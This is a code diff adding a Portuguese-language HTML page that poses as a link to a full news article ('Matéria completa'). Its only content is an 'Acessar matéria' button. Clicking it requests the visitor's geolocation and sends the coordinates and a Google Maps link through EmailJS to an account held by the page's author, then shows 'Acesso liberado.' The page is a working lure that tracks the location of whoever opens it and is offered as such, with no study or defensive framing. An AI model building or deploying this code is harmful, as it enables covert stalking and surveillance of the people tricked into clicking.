@@ -1,0 +1,68 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Matéria completa</title>
+
+<script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+
+<script>
+(function(){
+   emailjs.init("jTpM8SAyhtEwsEy-y");
+})();
+</script>
+
+</head>
+
+<body style="font-family: Arial; text-align:center; padding:40px;">
+
+<button onclick="confirmarEnvio()" 
+style="padding:12px 20px; background:#007BFF; color:white; border:none; border-radius:5px;">
+Acessar matéria
+</button>
+
+<script>
+
+function confirmarEnvio(){
+   if(confirm("Acessar a matéria?")){
+      enviarLocalizacao();
+   }
+}
+
+function enviarLocalizacao(){
+   if(navigator.geolocation){
+      navigator.geolocation.getCurrentPosition(function(pos){
+
+         var latitude = pos.coords.latitude;
+         var longitude = pos.coords.longitude;
+
+         var templateParams = {
+            latitude: latitude,
+            longitude: longitude,
+            maps_link: "https://www.google.com/maps?q=" + latitude + "," + longitude
+         };
+
+         emailjs.send("service_zp5eb4f", "template_6gx9yc9", templateParams)
+         .then(function(response) {
+            alert("Acesso liberado.");
+         }, function(error) {
+            alert("Erro ao enviar.");
+         });
+
+      }, function(){
+         alert("Permissão negada.");
+      });
+   } else {
+      alert("Geolocalização não suportada.");
+   }
+}
+
+</script>
+
+</body>
+</html>
+
+
+
+
